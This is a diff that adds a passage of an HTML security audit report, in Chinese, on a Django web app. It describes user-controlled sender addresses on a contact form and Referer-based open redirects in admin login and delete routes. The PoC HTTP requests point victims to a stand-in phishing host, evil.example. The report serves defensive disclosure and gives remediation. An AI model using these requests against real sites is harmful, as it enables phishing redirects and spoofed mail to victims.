+POST /contact/ HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+sender=overtheramp@victim.example&subject=Hello&message=your password is expired
+```
+
+预期：服务端执行
+`send_mail(subject, message, sender, ['ylinux.admin@gmail.com','lijian.gnu@gmail.com', 'overtheramp@victim.example'])`
+（home/views.py:42-46）—— `sender` 同时作 from_email 与收件人。若站点配置了真实 SMTP，则会以 `sender` 为发件人向受害者发信。
+
+同类：admin/views.py:384-396 的 email_to_all 同样把表单 sender 当 from_email，并向全部用户逐个发送。
+
+备注：EmailField 校验可能拦住带换行符的邮件头注入，因此本条风险主要在“发信源/收件人由用户控制”而非纯头注入。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核对 sender 在 send_mail 两个位置上的使用）] 确认：1) home/views.py:40 sender = form.cleaned_data['sender']；2) :43 recipients.append(sender)；3) :46 send_mail(subject,message,sender,recipients) —— sender 同时作 from_email 与收件人；4) admin/views.py:384-396 同样的 sender 作 from_email 并向全用户逐个发送。注：settings.py:29-33 邮件配置全空，当前环境下可能无法真实发信，故定 medium。未提交实际表单。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无截图工具；且邮件配置全空，未做发送验证。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无截图工具；且邮件配置全空，未做发送验证。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 把 from_email 固定为 settings.DEFAULT_FROM_EMAIL，不得使用用户输入；2) 不要将用户输入追加进 recipients；3) 对公开联系表单加频率限制/验证码；4) admin 的 email_to_all 同样固定发件人，并对 subject/message 剔除 \r\n。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="open_redirect" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-020</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (4.2)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">open_redirect</span>
+          </div>
+          <h3>admin 登录与删改后使用可控的 HTTP_REFERER 跳转，可被用于外部钓鱼重定向</h3>
+          <p class="summary">admin.logout 分支的开放重定向已单独登记；此处补充 admin 模块内另外几处同根因面：admin/login（views.py:65 把 HTTP_REFERER 存入 session['previous_url']，登录成功后于 :62 无条件 HttpResponseRedirect 到该值），以及四个删除动作（:133、:192、:257、:354）都在 HttpResponseRedirect(request.META.get('HTTP_REFERER', '/')) 中使用客户端可控的 Referer 头。因 Referer 完全由客户端构造，攻击者可让登录成功后的后台页面直接跳到外部钓鱼站。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 4.2/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:L/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可构造带外部 Referer 的请求，使后台登录成功后被重定向到外部钓鱼页；登录完成后跳转外部页面时受害者刚输入过后台口令，钓鱼可信度极高，可进一步收集更高权限凭据。删改操作后重定向到外部域名也使攻击者能判断请求是否已被处理。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现
+
+1. 后台登录分支（匿名可达 /admin/login/）：
+```http
+GET /admin/login/ HTTP/1.1
+Referer: http://evil.example/phish
+```
+服务端将 `request.session['previous_url'] = request.META.get('HTTP_REFERER','/')`（views.py:65）存进会话。
+
+2. 提交登录（POST /admin/login/）：
+登录成功后执行 `HttpResponseRedirect(request.session.get('previous_url','/'))`（views.py:62）
+→ 302 Location: http://evil.example/phish。
+
+3. 同模式（任意后台 del 路由）：
+```http
+GET /admin/catalog/1/del/ HTTP/1.1
+Referer: http://evil.example/phish
+Cookie: sessionid=<有 ydata.delete_catalog 的会话>
+```
+→ 删除后 302 跳转至外部 Referer（views.py:354）。
+
+（实测参照：/account/logout/?next=http://evil.example/phish 返回 302 Location: http://evil.example/phish，已证实项目未做任何同源校验；本条为同一根因在 admin 侧的变体，且来源改为可任意伪造的 Referer 头。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核实 Referer 到 HttpResponseRedirect 的数据流）；未做带 Referer 的动态实测] 确认：1) admin/views.py:65 `request.session['previous_url'] = request.META.get('HTTP_REFERER', '/')`；2) :62 `return HttpResponseRedirect(request.session.get('previous_url','/'))`（登录成功后直接使用该值，无同源校验）；3) :354 `return HttpResponseRedirect(request.META.get('HTTP_REFERER', '/'))`（del_catalog 删除后）；4) 参照：已实测 /account/logout/?next=http://evil.example/phish 返回 302 Location: http://evil.example/phish，证实项目未做任何同源校验。未携带特制 Referer 头实测 admin 路径。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具；本条以代码审查 + 同根因的 /account/logout/ 实测 302 为旁证。" alt="无截图：代码审查结论（同根因参照 F-005 的实测 302 响应）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具；本条以代码审查 + 同根因的 /account/logout/ 实测 302 为旁证。</p>'"><p>无截图：代码审查结论（同根因参照 F-005 的实测 302 响应）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 删除用 HTTP_REFERER 作重定向目标的写法，改为固定跳转或先从服务端白名单（如 reverse('admin:index')）取值；2) 所有重定向目标统一过 url_has_allowed_host_and_scheme() 同源校验；3) 后台登录成功后跳固定首页而非会话内地址。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
